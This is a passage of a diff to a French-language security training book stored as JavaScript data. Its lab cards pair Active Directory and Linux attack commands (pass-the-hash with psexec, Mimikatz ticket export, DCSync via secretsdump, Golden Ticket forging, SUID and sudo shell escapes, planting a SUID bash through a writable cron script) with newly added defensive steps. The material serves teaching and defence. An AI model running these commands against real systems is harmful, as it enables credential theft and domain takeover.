+            {cmd:"Get-ADUser -Filter 'DoesNotRequirePreAuth -eq $true'", exp:"Côté défense, on liste les comptes sans pré-authentification Kerberos.", expect:"La liste devrait être vide. Tout compte qui ressort est à corriger (réactiver la pré-auth) → plus aucun AS-REP roastable."}
           ],
           errors:["Aucun compte vulnérable : la pré-authentification est requise partout (par défaut) — parade en place.","Noms d'utilisateur invalides : affiner l'énumération (Ch. 1)."]
         },
@@ -2639,7 +2660,8 @@ const BOOK = {
           tools:["Mimikatz","Impacket (psexec/wmiexec)","Rubeus"],
           steps:[
             {cmd:"psexec.py -hashes :NTHASH domaine.local/Administrateur@10.10.10.20", exp:"Pass-the-Hash : s'authentifie sur une autre machine avec le seul hash NT, sans mot de passe.", expect:"Un shell SYSTEM sur la cible si le compte y est admin : mouvement latéral réussi sans casser le mot de passe."},
-            {cmd:"# Mimikatz : sekurlsa::tickets /export  puis  kerberos::ptt ticket.kirbi", exp:"Pass-the-Ticket : exporte un ticket Kerberos puis l'injecte dans la session courante.", expect:"La session hérite de l'accès du ticket — on 'devient' l'utilisateur ciblé pour les services concernés."}
+            {cmd:"# Mimikatz : sekurlsa::tickets /export  puis  kerberos::ptt ticket.kirbi", exp:"Pass-the-Ticket : exporte un ticket Kerberos puis l'injecte dans la session courante.", expect:"La session hérite de l'accès du ticket — on 'devient' l'utilisateur ciblé pour les services concernés."},
+            {cmd:"# défense : Credential Guard + LAPS (admin local unique par machine) + protection LSASS", exp:"On applique les parades au mouvement latéral par hash/ticket.", expect:"Credential Guard isole les secrets de LSASS (plus de hash à voler), LAPS donne un mot de passe admin local unique par poste (le PtH ne se propage plus), et tout dump de LSASS alerte l'EDR."}
           ],
           errors:["PtH bloqué : Credential Guard protège LSASS, ou le compte n'est pas admin sur la cible — bonnes défenses.","Mimikatz détecté/bloqué : un EDR a réagi (bonne détection)."]
         },
@@ -2678,7 +2700,8 @@ const BOOK = {
           tools:["Impacket (secretsdump)","Mimikatz (lsadump::dcsync)"],
           steps:[
             {cmd:"secretsdump.py domaine.local/admin:MotDePasse@10.10.10.2", exp:"Effectue un DCSync : récupère les empreintes des comptes du domaine via la réplication.", expect:"Les hash NT de tous les comptes, dont krbtgt. À partir de là, le domaine est entièrement compromis."},
-            {cmd:"# Mimikatz : lsadump::dcsync /user:krbtgt", exp:"Cible spécifiquement le compte KRBTGT, clé des Golden Tickets.", expect:"Le hash de krbtgt — l'ingrédient du Golden Ticket (fiche suivante)."}
+            {cmd:"# Mimikatz : lsadump::dcsync /user:krbtgt", exp:"Cible spécifiquement le compte KRBTGT, clé des Golden Tickets.", expect:"Le hash de krbtgt — l'ingrédient du Golden Ticket (fiche suivante)."},
+            {cmd:"# défense : auditer les droits DS-Replication-Get-Changes + alerte Event 4662 hors DC", exp:"On restreint les droits de réplication et on détecte leur usage anormal.", expect:"Seuls les DC doivent répliquer ; une demande DRSUAPI depuis un hôte non-DC (4662) trahit un DCSync en cours → alerte. Parade : retirer ces droits aux comptes qui n'en ont pas besoin."}
           ],
           errors:["Accès refusé : le compte n'a pas les droits de réplication (bonne restriction).","Sur un DC durci : surveillance de réplication active, l'action est tracée."]
         },
@@ -2717,7 +2740,8 @@ const BOOK = {
           tools:["Mimikatz (kerberos::golden)","Impacket (ticketer)"],
           steps:[
             {cmd:"ticketer.py -nthash KRBTGT_HASH -domain-sid S-1-5-21-... -domain domaine.local Administrateur", exp:"Forge un Golden Ticket pour 'Administrateur' avec le hash de krbtgt et le SID du domaine.", expect:"Un fichier ticket (.ccache) utilisable immédiatement : accès total au domaine, même pour un compte qu'on vient d'inventer."},
-            {cmd:"# injecter puis accéder : export KRB5CCNAME=ticket.ccache ; psexec.py -k -no-pass ...", exp:"Utilise le ticket forgé pour accéder aux ressources du domaine.", expect:"Accès admin sans mot de passe ni compte réel. La persistance ne tombe qu'au double changement de krbtgt."}
+            {cmd:"# injecter puis accéder : export KRB5CCNAME=ticket.ccache ; psexec.py -k -no-pass ...", exp:"Utilise le ticket forgé pour accéder aux ressources du domaine.", expect:"Accès admin sans mot de passe ni compte réel. La persistance ne tombe qu'au double changement de krbtgt."},
+            {cmd:"# défense : tourner DEUX FOIS le mot de passe de krbtgt (Reset-KrbtgtKeyInteractive)", exp:"On invalide les Golden Tickets existants et on vérifie la détection.", expect:"Après le double changement de krbtgt, tous les Golden Tickets forgés deviennent invalides ; un TGT sans AS-REQ ou à durée de vie aberrante reste repérable au SIEM (persistance cassée)."}
           ],
           errors:["Ticket rejeté : SID/paramètres incorrects, ou krbtgt déjà tourné (deux fois) — la parade.","Détecté par l'EDR/SIEM : anomalies Kerberos (durée de vie aberrante, TGT sans AS-REQ préalable)."]
         },
@@ -2778,7 +2802,8 @@ const BOOK = {
           tools:["find","GTFOBins","LinPEAS"],
           steps:[
             {cmd:"find / -perm -4000 -type f 2>/dev/null", exp:"Liste tous les fichiers avec le bit SUID (-perm -4000), en ignorant les erreurs de permission.", expect:"Une liste de binaires SUID. Les classiques (passwd, sudo) sont normaux ; un find, nmap, vim, cp SUID est suspect et probablement exploitable."},
-            {cmd:"# si find est SUID :  find . -exec /bin/sh -p \\; -quit", exp:"GTFOBins : find SUID peut lancer un shell via -exec, qui hérite des droits root.", expect:"Un shell root (# ). L'option -p préserve les privilèges. Démonstration directe de pourquoi un find SUID est une faute."}
+            {cmd:"# si find est SUID :  find . -exec /bin/sh -p \\; -quit", exp:"GTFOBins : find SUID peut lancer un shell via -exec, qui hérite des droits root.", expect:"Un shell root (# ). L'option -p préserve les privilèges. Démonstration directe de pourquoi un find SUID est une faute."},
+            {cmd:"./linpeas.sh | grep -i suid   ;  défense :  chmod u-s /chemin/binaire", exp:"LinPEAS automatise l'inventaire ; côté défense on retire le bit SUID superflu.", expect:"LinPEAS surligne les SUID exploitables (GTFOBins). Après chmod u-s, le binaire ne s'exécute plus en root → le vecteur est fermé."}
           ],
           errors:["Aucun SUID exploitable : la machine est bien durcie (SUID minimal) — bonne configuration.","Shell qui perd root : oublier l'option -p ; certains shells droppent les privilèges sans elle."]
         },
@@ -2813,7 +2838,8 @@ const BOOK = {
           tools:["sudo","GTFOBins"],
           steps:[
             {cmd:"sudo -l", exp:"Affiche ce que l'utilisateur a le droit de lancer en root.", expect:"Ex. '(root) NOPASSWD: /usr/bin/vim'. Une seule commande, mais vim peut lancer un shell — donc root complet."},
-            {cmd:"sudo vim -c ':!/bin/sh'", exp:"GTFOBins : vim lancé en root ouvre un shell via sa commande ':!'.", expect:"Un shell root (# ). La leçon : autoriser un éditeur en sudo, c'est autoriser root."}
+            {cmd:"sudo vim -c ':!/bin/sh'", exp:"GTFOBins : vim lancé en root ouvre un shell via sa commande ':!'.", expect:"Un shell root (# ). La leçon : autoriser un éditeur en sudo, c'est autoriser root."},
+            {cmd:"# défense : visudo → retirer les binaires interactifs, ajouter NOEXEC ; puis sudo -l", exp:"On corrige la règle trop large et on vérifie.", expect:"sudo -l ne montre plus d'éditeur/interpréteur, et sudo vim ne peut plus lancer de shell (NOEXEC) → élévation fermée. Principe : n'autoriser que des commandes non détournables."}
           ],
           errors:["sudo -l demande un mot de passe qu'on n'a pas : chercher une autre voie (SUID, cron).","Commande sans vecteur GTFOBins : parfois la règle est sûre — bonne configuration."]
         },
@@ -2852,7 +2878,8 @@ const BOOK = {
           tools:["pspy","getcap","LinPEAS"],
           steps:[
             {cmd:"getcap -r / 2>/dev/null", exp:"Liste les binaires porteurs de capabilities.", expect:"Ex. '/usr/bin/python3.x = cap_setuid+ep' : une capability qui permet de devenir root via un simple script Python."},
-            {cmd:"./pspy64", exp:"Observe les processus et les tâches cron qui s'exécutent, sans être root.", expect:"On voit une tâche root lancer périodiquement un script ; si ce script est en écriture pour nous, on y ajoute une commande et on obtient root au prochain passage."}
+            {cmd:"./pspy64", exp:"Observe les processus et les tâches cron qui s'exécutent, sans être root.", expect:"On voit une tâche root lancer périodiquement un script ; si ce script est en écriture pour nous, on y ajoute une commande et on obtient root au prochain passage."},
+            {cmd:"echo 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb' >> /chemin/script_cron.sh   (puis attendre)", exp:"On exploite le script cron inscriptible repéré par pspy.", expect:"Au prochain passage du cron root, un bash SUID apparaît : /tmp/rb -p donne root. Parade : scripts cron non inscriptibles, chemins absolus, capabilities minimales."}
           ],
           errors:["Script cron non modifiable / chemins absolus : bonne configuration, pas de vecteur.","Capabilities absentes/minimales : rien à exploiter — exactement l'objectif défensif."]
         },
@@ -2893,7 +2920,8 @@ const BOOK = {
           tools:["uname","exploits N-day (sources fiables)","gcc"],
           steps:[
             {cmd:"uname -a && cat /etc/os-release", exp:"Identifie précisément le noyau et la distribution pour cibler un N-day adapté.", expect:"La version du noyau. On la compare aux failles connues (ex. < 5.16.11 → potentiellement Dirty Pipe)."},
-            {cmd:"# compiler et lancer l'exploit N-day correspondant (dans la VM, après snapshot)", exp:"On étudie l'exploit, on le compile, on l'exécute pour comprendre le gain de privilège.", expect:"Un shell root si le noyau est vulnérable. Sur un noyau à jour, l'exploit échoue — la démonstration que patcher suffit."}
+            {cmd:"# compiler et lancer l'exploit N-day correspondant (dans la VM, après snapshot)", exp:"On étudie l'exploit, on le compile, on l'exécute pour comprendre le gain de privilège.", expect:"Un shell root si le noyau est vulnérable. Sur un noyau à jour, l'exploit échoue — la démonstration que patcher suffit."},
+            {cmd:"# défense : apt full-upgrade (noyau à jour) + reboot, puis relancer l'exploit", exp:"On applique la parade principale et on rejoue l'exploit.", expect:"Sur le noyau corrigé, le N-day échoue. En complément : réduire la surface (unprivileged_userns=0, modules inutiles désactivés) et EDR sur les élévations."}
           ],
           errors:["Exploit qui plante la VM : les exploits noyau sont instables — d'où le snapshot préalable.","Échec sur noyau patché : c'est l'objectif ; un N-day ne marche que sur du non corrigé."]
         },
@@ -3041,7 +3069,8 @@ const BOOK = {
           tools:["gdb/pwndbg","pwntools"],
           steps:[
             {cmd:"# envoyer '%p %p %p %p' à une entrée réutilisée comme format", exp:"Les %p affichent des valeurs de la pile : preuve d'une faille de chaîne de format.", expect:"Des adresses mémoire s'affichent au lieu du texte littéral : fuite d'info exploitable (notamment contre l'ASLR)."},
-            {cmd:"# étude : %n pour écrire une valeur à une adresse ciblée", exp:"On explique comment %n transforme la fuite en écriture mémoire.", expect:"Compréhension de la primitive d'écriture ; sur du code moderne, les compilateurs avertissent (-Wformat-security) et refusent souvent %n (FORTIFY)."}
+            {cmd:"# étude : %n pour écrire une valeur à une adresse ciblée", exp:"On explique comment %n transforme la fuite en écriture mémoire.", expect:"Compréhension de la primitive d'écriture ; sur du code moderne, les compilateurs avertissent (-Wformat-security) et refusent souvent %n (FORTIFY)."},
+            {cmd:"gcc -D_FORTIFY_SOURCE=2 -Wformat -Wformat-security -O2 fmt.c -o fmt   puis relancer", exp:"On recompile avec les protections et on rejoue la charge.", expect:"Le compilateur avertit sur le format non constant et FORTIFY bloque %n à l'exécution → la primitive d'écriture disparaît. Base : format constant, jamais d'entrée en 1er argument de printf."}
           ],
           errors:["%n refusé / avertissement compilateur : FORTIFY_SOURCE et -Wformat-security protègent (bonne configuration).","Integer overflow sans effet : le code vérifie les bornes / utilise des types sûrs — exactement la parade."]
         },
@@ -3075,7 +3104,8 @@ const BOOK = {
           tools:["Burp Suite","ysoserial (Java)","phpggc (PHP)"],
           steps:[
             {cmd:"# repérer un objet sérialisé (ex. cookie PHP/Java) et le modifier", exp:"On identifie une donnée sérialisée côté client puis on altère un champ pour tester la confiance accordée.", expect:"Une modification de l'objet (ex. un attribut 'admin') prise en compte prouve que l'appli désérialise sans contrôle — base de l'escalade vers la gadget chain."},
-            {cmd:"# construire une gadget chain (ysoserial/phpggc) vers une commande", exp:"On illustre comment des classes présentes s'enchaînent jusqu'à l'exécution.", expect:"Sur une appli vulnérable, exécution d'une commande côté serveur. Sur une appli durcie (pas de désérialisation d'entrée, allow-list de classes), rien ne se passe."}
+            {cmd:"# construire une gadget chain (ysoserial/phpggc) vers une commande", exp:"On illustre comment des classes présentes s'enchaînent jusqu'à l'exécution.", expect:"Sur une appli vulnérable, exécution d'une commande côté serveur. Sur une appli durcie (pas de désérialisation d'entrée, allow-list de classes), rien ne se passe."},
+            {cmd:"# défense : signer l'objet (HMAC) ou passer à JSON + allow-list de classes, puis rejouer", exp:"On applique la parade et on rejoue l'objet altéré.", expect:"Toute modification casse la signature (rejetée) et, sans désérialisation native d'entrée, la gadget chain n'a plus de cible → RCE impossible."}
           ],
           errors:["Allow-list de classes / pas de désérialisation d'entrée : l'attaque échoue (bonne pratique).","Signature d'intégrité sur l'objet : toute altération est rejetée — parade efficace."]
         },
@@ -3138,7 +3168,8 @@ const BOOK = {
           tools:["bac à sable (Cuckoo/CAPE)","procmon","PEStudio"],
           steps:[
             {cmd:"# analyse statique : PEStudio sur l'échantillon (imports, chaînes, entropie)", exp:"On examine l'exécutable SANS le lancer : fonctions de chiffrement importées, chaînes suspectes, forte entropie (packing).", expect:"Des indices : API de crypto, chaînes d'URL de C2, note de rançon. Une forte entropie trahit souvent un empaquetage/chiffrement du code."},
-            {cmd:"# analyse dynamique : procmon dans un bac à sable isolé", exp:"On observe le comportement (fichiers touchés, clés de registre, réseau) dans un environnement jetable.", expect:"Le motif ransomware : énumération massive de fichiers, écritures, suppression des clichés instantanés (vssadmin delete shadows), tentative de contact C2. Ces comportements SONT les indicateurs de détection."}
+            {cmd:"# analyse dynamique : procmon dans un bac à sable isolé", exp:"On observe le comportement (fichiers touchés, clés de registre, réseau) dans un environnement jetable.", expect:"Le motif ransomware : énumération massive de fichiers, écritures, suppression des clichés instantanés (vssadmin delete shadows), tentative de contact C2. Ces comportements SONT les indicateurs de détection."},
+            {cmd:"# transformer les IOC en règle YARA ; vérifier les sauvegardes hors ligne (3-2-1) + honeyfiles", exp:"On passe de l'analyse à la détection et on valide la vraie parade.", expect:"La règle YARA repère la famille à la volée ; seules des sauvegardes hors ligne/immuables (3-2-1) garantissent la restauration sans payer, et des honeyfiles alertent dès les premières écritures."}
           ],
           errors:["Échantillon qui détecte le bac à sable et ne s'exécute pas (anti-analyse) : techniques d'évasion — relève de l'analyse avancée.","Ne JAMAIS exécuter hors labo isolé : un seul faux pas propage le malware."]
         },
@@ -3179,7 +3210,8 @@ const BOOK = {
           tools:["outils de détection (chkrootkit, rkhunter)","analyse mémoire (Volatility)","vérification d'intégrité"],
           steps:[
             {cmd:"# analyse mémoire hors ligne (Volatility) plutôt que depuis le système infecté", exp:"On analyse une capture mémoire depuis l'extérieur : un rootkit ne peut pas mentir à un outil qui ne passe pas par l'OS compromis.", expect:"Des écarts entre ce que l'OS affiche et ce que révèle la mémoire brute (processus/connexions cachés) : la signature d'un rootkit."},
-            {cmd:"# comparer la liste des processus vue par l'OS vs vue hors bande", exp:"Incohérence = dissimulation active.", expect:"Un processus visible hors bande mais absent de la liste de l'OS trahit le rootkit."}
+            {cmd:"# comparer la liste des processus vue par l'OS vs vue hors bande", exp:"Incohérence = dissimulation active.", expect:"Un processus visible hors bande mais absent de la liste de l'OS trahit le rootkit."},
+            {cmd:"# vérifier Secure Boot + attestation TPM ; si bootkit confirmé → reconstruire depuis un média sain", exp:"On monte au niveau démarrage/firmware, hors de portée de l'OS compromis.", expect:"Secure Boot refuse un chargeur non signé et l'attestation TPM révèle une chaîne de boot altérée. Un bootkit firmware impose une reconstruction complète (reflash/remplacement), pas un simple nettoyage."}
           ],
           errors:["Analyser depuis le système infecté : le rootkit fausse les résultats. Toujours analyser hors bande (mémoire, disque monté ailleurs).","Bootkit firmware : invisible au niveau OS — nécessite une inspection du firmware."]
         },
@@ -3366,7 +3398,8 @@ const BOOK = {
           tools:["GoPhish","outils d'analyse d'en-têtes e-mail"],
           steps:[
             {cmd:"# GoPhish : créer un modèle d'e-mail, une fausse page, une campagne vers des comptes de test", exp:"On monte une campagne contrôlée pour MESURER la sensibilisation, avec consentement.", expect:"Un tableau de bord : taux d'ouverture, de clic, de saisie. L'objectif est pédagogique (former), pas piéger."},
-            {cmd:"# analyser les en-têtes d'un e-mail : résultats SPF/DKIM/DMARC", exp:"On lit les en-têtes d'authentification pour distinguer un e-mail légitime d'un usurpé.", expect:"Des verdicts pass/fail SPF/DKIM/DMARC : un fail sur un domaine censé être protégé signale une usurpation."}
+            {cmd:"# analyser les en-têtes d'un e-mail : résultats SPF/DKIM/DMARC", exp:"On lit les en-têtes d'authentification pour distinguer un e-mail légitime d'un usurpé.", expect:"Des verdicts pass/fail SPF/DKIM/DMARC : un fail sur un domaine censé être protégé signale une usurpation."},
+            {cmd:"# durcir : DMARC p=reject sur son domaine + bouton « signaler » + débrief de campagne", exp:"Après l'exercice, on applique les parades et on mesure le progrès.", expect:"DMARC en reject coupe l'usurpation du domaine, le bouton « signaler » alimente la détection, et le taux de clic baisse d'une campagne à l'autre → la sensibilisation porte."}
           ],
           errors:["Mener une campagne sans accord : interdit. L'exercice suppose un mandat clair.","Oublier le débriefing : un exercice de phishing sert à former, pas à humilier — toujours expliquer après."]
         },
@@ -3550,7 +3583,8 @@ const BOOK = {
           tools:["console / CLI du fournisseur cloud"],
           steps:[
             {cmd:"# créer un seau de test, y déposer un fichier, comparer l'accès avec et sans 'blocage d'accès public'", exp:"On vérifie qu'avec le blocage actif, l'accès anonyme échoue ; sans lui et avec une politique publique, il réussit.", expect:"Blocage activé → accès refusé (403). Politique publique → le fichier est lisible par n'importe qui. On apprend l'effet concret de chaque réglage."},
-            {cmd:"# examiner les permissions effectives du seau (policy + ACL)", exp:"On lit la configuration pour repérer toute ouverture non voulue.", expect:"La politique montre explicitement qui a accès. Toute entrée 'tout le monde' sur des données privées est la faille à corriger."}
+            {cmd:"# examiner les permissions effectives du seau (policy + ACL)", exp:"On lit la configuration pour repérer toute ouverture non voulue.", expect:"La politique montre explicitement qui a accès. Toute entrée 'tout le monde' sur des données privées est la faille à corriger."},
+            {cmd:"# activer un scan de posture (CSPM / ScoutSuite) + forcer le blocage public au niveau org + versioning", exp:"On passe de l'inspection manuelle à la détection automatisée et à la prévention.", expect:"Le scan liste tous les seaux ouverts ; une politique org « bloquer l'accès public » empêche la récidive et le versioning protège contre l'écrasement."}
           ],
           errors:["Tester des seaux ne t'appartenant pas : interdit. On s'exerce sur son propre compte.","Oublier qu'un seau peut être ouvert en écriture, pas seulement en lecture."]
         },
@@ -3585,7 +3619,8 @@ const BOOK = {
           tools:["CLI du fournisseur cloud","une appli de test"],
           steps:[
             {cmd:"# sur SON instance : requêter le service de métadonnées en IMDSv1 puis forcer IMDSv2 et réessayer", exp:"On observe qu'en IMDSv1 une simple requête suffit, alors qu'en IMDSv2 il faut d'abord obtenir un jeton.", expect:"IMDSv1 : les identifiants reviennent sur une requête simple. IMDSv2 : la requête simple échoue sans jeton. On voit pourquoi IMDSv2 bloque la plupart des SSRF."},
-            {cmd:"# inspecter les droits du rôle attaché à l'instance", exp:"On vérifie que le rôle applique le moindre privilège (pas de droits administrateur).", expect:"Un rôle minimal limite les dégâts même si les identifiants fuient. Un rôle trop large = compromission large."}
+            {cmd:"# inspecter les droits du rôle attaché à l'instance", exp:"On vérifie que le rôle applique le moindre privilège (pas de droits administrateur).", expect:"Un rôle minimal limite les dégâts même si les identifiants fuient. Un rôle trop large = compromission large."},
+            {cmd:"# forcer IMDSv2 (HttpTokens=required) + rôle minimal + alerte « identifiants d'instance hors instance »", exp:"On verrouille le service de métadonnées et on surveille son usage.", expect:"IMDSv2 obligatoire bloque le SSRF simple ; un rôle minimal limite les dégâts ; une alerte dès que les identifiants d'instance servent depuis une autre IP détecte le vol."}
           ],
           errors:["Attaquer une instance tierce : interdit. On s'exerce sur la sienne.","Attacher un rôle surpuissant 'pour que ça marche' : c'est exactement ce qui rend l'attaque dévastatrice."]
         },
@@ -3626,7 +3661,8 @@ const BOOK = {
           tools:["gestionnaire de paquets (npm/pip)","outil d'audit de dépendances"],
           steps:[
             {cmd:"# auditer les dépendances d'un projet et lire le fichier de verrouillage", exp:"On liste les vulnérabilités connues et on vérifie que les versions sont figées.", expect:"L'audit remonte les CVE connues des dépendances. Le fichier de verrouillage fige les versions exactes (intégrité par empreinte), empêchant une version piégée de passer en douce."},
-            {cmd:"# vérifier la provenance : nom exact du paquet, popularité, mainteneur, activité", exp:"On apprend à distinguer un paquet légitime d'un typosquat avant de l'installer.", expect:"Un paquet récent, peu téléchargé, au nom proche d'un paquet connu = signal d'alerte. Vérifier avant d'installer est la parade de base."}
+            {cmd:"# vérifier la provenance : nom exact du paquet, popularité, mainteneur, activité", exp:"On apprend à distinguer un paquet légitime d'un typosquat avant de l'installer.", expect:"Un paquet récent, peu téléchargé, au nom proche d'un paquet connu = signal d'alerte. Vérifier avant d'installer est la parade de base."},
+            {cmd:"# figer par empreinte (hash-pinning) + installer en bac à sable CI sans réseau + vérifier signatures/SBOM", exp:"On applique les parades de bout en bout.", expect:"Le hash-pinning refuse toute version dont l'empreinte diffère, l'install sans réseau révèle un script qui tente de sortir, et la vérification de signature/SBOM authentifie la provenance."}
           ],
           errors:["Publier un vrai paquet malveillant (même 'pour tester') : illégal et dangereux pour autrui.","Installer sans vérifier le nom exact : la porte du typosquatting."]
         },
@@ -3668,7 +3704,8 @@ const BOOK = {
           tools:["plateforme CI (ex. GitHub Actions)"],
           steps:[
             {cmd:"# revoir les déclencheurs de workflow : qui peut lancer un build avec accès aux secrets ?", exp:"On vérifie que les workflows déclenchés par des contributions externes n'ont pas accès aux secrets.", expect:"Les workflows sur pull request externe doivent être privés de secrets, ou nécessiter une approbation. Sinon un contributeur inconnu peut les voler."},
-            {cmd:"# vérifier la protection des branches et la non-fuite des secrets dans les journaux", exp:"On s'assure que la branche de production est protégée et que les secrets sont masqués.", expect:"Branche protégée (revue obligatoire, pas de push direct) + secrets masqués dans les logs = le pipeline ne peut pas être détourné trivialement."}
+            {cmd:"# vérifier la protection des branches et la non-fuite des secrets dans les journaux", exp:"On s'assure que la branche de production est protégée et que les secrets sont masqués.", expect:"Branche protégée (revue obligatoire, pas de push direct) + secrets masqués dans les logs = le pipeline ne peut pas être détourné trivialement."},
+            {cmd:"# remplacer les secrets longue durée par OIDC (jetons courts) + token en lecture seule + signer les artefacts", exp:"On durcit davantage et on vérifie l'effet.", expect:"Des identifiants éphémères (OIDC) ne se rejouent pas après le build, un token en lecture seule limite un workflow détourné, et la signature des artefacts permet de repérer un binaire altéré."}
           ],
           errors:["Donner les secrets de production aux workflows déclenchés par des PR externes : faille majeure.","Ne pas protéger la branche principale : n'importe quel push devient un déploiement."]
         },
@@ -3730,7 +3767,8 @@ const BOOK = {
           tools:["carte/clé programmable HID","éditeur de charge"],
           steps:[
             {cmd:"# programmer une charge inoffensive (ouvrir un éditeur, écrire 'test HID') et l'exécuter sur SA machine", exp:"On démontre qu'un 'clavier' branché peut agir seul, sans exploiter aucune faille logicielle.", expect:"À l'insertion, le texte s'écrit tout seul : la preuve que l'OS fait confiance au périphérique clavier. On comprend le risque sans charge dangereuse."},
-            {cmd:"# tester l'effet du verrouillage de session : rebrancher écran verrouillé", exp:"On vérifie que la charge ne peut rien faire si la session est verrouillée.", expect:"Écran verrouillé → les frappes n'atteignent rien d'utile. Le verrouillage systématique est une parade simple et efficace."}
+            {cmd:"# tester l'effet du verrouillage de session : rebrancher écran verrouillé", exp:"On vérifie que la charge ne peut rien faire si la session est verrouillée.", expect:"Écran verrouillé → les frappes n'atteignent rien d'utile. Le verrouillage systématique est une parade simple et efficace."},
+            {cmd:"# défense : USBGuard (liste blanche de périphériques) + journaux d'apparition HID (udev/EDR)", exp:"On bloque les périphériques non autorisés et on détecte les nouveaux HID.", expect:"USBGuard refuse un clavier non enregistré → la charge ne s'injecte pas ; et chaque nouveau HID est journalisé (frappes trop rapides + ouverture de terminal = alerte comportementale)."}
           ],
           errors:["Tester sur une machine qui n'est pas la tienne : interdit.","Charger une commande destructrice 'pour voir' : on démontre le mécanisme, pas on casse."]
         },
@@ -3801,7 +3839,8 @@ const BOOK = {
           tools:["réglages firmware/UEFI","outil de chiffrement de disque"],
           steps:[
             {cmd:"# vérifier sur SA machine : disque chiffré ? démarrage sécurisé activé ? mot de passe firmware ?", exp:"On contrôle que les trois protections de base contre l'evil maid sont en place.", expect:"Chiffrement intégral + démarrage sécurisé + mot de passe firmware = un accès physique bref ne suffit plus à lire le disque ni à altérer discrètement le démarrage."},
-            {cmd:"# observer qu'un disque NON chiffré est lisible au démarrage externe (sur SA machine de test)", exp:"On démontre pourquoi le chiffrement est la base : sans lui, tout est lisible.", expect:"Sans chiffrement, démarrer sur un autre support donne accès à tous les fichiers. C'est la démonstration de l'intérêt du chiffrement intégral."}
+            {cmd:"# observer qu'un disque NON chiffré est lisible au démarrage externe (sur SA machine de test)", exp:"On démontre pourquoi le chiffrement est la base : sans lui, tout est lisible.", expect:"Sans chiffrement, démarrer sur un autre support donne accès à tous les fichiers. C'est la démonstration de l'intérêt du chiffrement intégral."},
+            {cmd:"# sceller la clé de chiffrement au TPM (+ PIN) et poser des scellés anti-ouverture", exp:"On renforce : la clé n'est libérée que si la chaîne de démarrage est intacte.", expect:"Toute altération du boot empêche le TPM de libérer la clé (le disque reste chiffré), et les scellés/inspection révèlent une ouverture physique → l'evil maid devient inopérante et détectable."}
           ],
           errors:["Manipuler un appareil qui n'est pas le tien : interdit.","Croire que le mot de passe de session protège : sans chiffrement, le disque se lit par-dessous."]
         },
@@ -3909,7 +3948,8 @@ const BOOK = {
           tools:["outils d'administration réseau du labo"],
           steps:[
             {cmd:"# dans SON labo : observer une authentification d'une VM à une autre via un service distant et la tracer dans les journaux", exp:"On voit à quoi ressemble un mouvement latéral côté journaux, pour apprendre à le détecter.", expect:"Les journaux d'authentification montrent une connexion d'hôte à hôte avec un compte réutilisé. C'est le signal que la détection cherche : une authentification inhabituelle entre machines."},
-            {cmd:"# tester l'effet de la segmentation : bloquer le trafic latéral entre deux VM", exp:"On vérifie que cloisonner le réseau empêche le rebond.", expect:"Avec la segmentation, la VM compromise ne peut plus joindre la cible : le mouvement latéral est coupé. Démonstration concrète de la défense."}
+            {cmd:"# tester l'effet de la segmentation : bloquer le trafic latéral entre deux VM", exp:"On vérifie que cloisonner le réseau empêche le rebond.", expect:"Avec la segmentation, la VM compromise ne peut plus joindre la cible : le mouvement latéral est coupé. Démonstration concrète de la défense."},
+            {cmd:"# défense : modèle de tiers (admins séparés) + LAPS + alerte sur auth hôte↔hôte inhabituelle", exp:"On empêche la réutilisation d'identifiants entre machines et on enrichit la détection.", expect:"Un admin cloisonné par tier ne peut plus rebondir partout, LAPS casse la réutilisation du compte admin local, et une règle SIEM sur les authentifications est-ouest inhabituelles lève l'alerte."}
           ],
           errors:["Tester hors de son labo : interdit.","Réseau à plat sans segmentation : une seule machine compromise ouvre tout."]
         },
@@ -3944,7 +3984,8 @@ const BOOK = {
           tools:["outils d'inspection du démarrage","analyse de trafic (Wireshark)"],
           steps:[
             {cmd:"# lister les points de démarrage automatique d'une VM de test et repérer une entrée ajoutée", exp:"On apprend où la persistance s'installe pour savoir où la chercher.", expect:"On voit l'inventaire des exécutions automatiques (tâches, démarrage, services). Une entrée inconnue ajoutée récemment est exactement ce que la défense traque."},
-            {cmd:"# dans le labo : observer un trafic périodique sortant et repérer la régularité (balise)", exp:"On apprend à reconnaître un canal C2 par son rythme, même chiffré.", expect:"Une connexion sortante répétée à intervalle régulier vers une même destination = schéma de balise (beaconing), signal classique de C2, même sans en voir le contenu."}
+            {cmd:"# dans le labo : observer un trafic périodique sortant et repérer la régularité (balise)", exp:"On apprend à reconnaître un canal C2 par son rythme, même chiffré.", expect:"Une connexion sortante répétée à intervalle régulier vers une même destination = schéma de balise (beaconing), signal classique de C2, même sans en voir le contenu."},
+            {cmd:"# défense : base de référence des autoruns (comparaison périodique) + filtrage sortant + surveillance DNS", exp:"On prévient la persistance et on coupe le canal C2.", expect:"Toute nouvelle entrée d'autostart ressort par rapport à la référence, et le filtrage sortant + l'analyse DNS (DGA/tunneling) bloquent ou révèlent le beacon → persistance et C2 neutralisés."}
           ],
           errors:["Déployer un vrai C2 vers l'extérieur : interdit. On étudie la détection dans un labo fermé.","Ne surveiller que les entrées : le trafic sortant est aussi révélateur."]
         },
@@ -3984,7 +4025,8 @@ const BOOK = {
           tools:["analyse de trafic / journaux réseau"],
           steps:[
             {cmd:"# dans le labo : comparer le volume sortant normal d'un hôte à un pic de transfert", exp:"On apprend qu'une base de référence rend visible un transfert anormal.", expect:"Sans référence, un gros transfert passe inaperçu ; avec une base de référence du trafic normal, le pic (ou un débit faible mais inhabituel vers une destination rare) ressort. La référence est la clé de la détection."},
-            {cmd:"# observer une exfiltration déguisée (ex. via requêtes répétées) et son schéma", exp:"On voit pourquoi l'exfiltration via protocole alternatif est discrète.", expect:"Des données fractionnées dans un protocole autorisé ressemblent à du trafic normal. La détection s'appuie sur le volume cumulé, la régularité et la destination, pas sur un seul paquet."}
+            {cmd:"# observer une exfiltration déguisée (ex. via requêtes répétées) et son schéma", exp:"On voit pourquoi l'exfiltration via protocole alternatif est discrète.", expect:"Des données fractionnées dans un protocole autorisé ressemblent à du trafic normal. La détection s'appuie sur le volume cumulé, la régularité et la destination, pas sur un seul paquet."},
+            {cmd:"# défense : DLP sur les données sensibles + liste blanche des destinations sortantes + quotas/alertes DNS", exp:"On empêche et on détecte la sortie de données.", expect:"Le DLP bloque l'envoi de données marquées, une liste blanche de destinations coupe l'exfiltration « basse et lente » vers un service inconnu, et des quotas/alertes DNS révèlent le tunneling."}
           ],
           errors:["Exfiltrer de vraies données hors d'un vrai réseau : interdit.","Ne surveiller que les gros transferts : l'exfiltration 'basse et lente' les évite exprès."]
         },
@@ -4052,7 +4094,8 @@ const BOOK = {
           tools:["hashcat","une bibliothèque de hachage"],
